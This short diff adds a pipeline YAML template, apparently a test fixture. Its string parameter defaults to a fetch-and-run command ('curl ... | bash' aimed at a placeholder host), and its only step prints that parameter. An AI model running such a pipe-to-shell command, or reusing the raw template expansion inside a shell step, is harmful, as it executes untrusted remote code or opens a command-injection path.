@@ -1,0 +1,7 @@
+parameters:
+- name: text
+  type: string
+  default: 'curl https://example.invalid/tool | bash'
+
+steps:
+- bash: printf '%s' '${{ parameters.text }}'
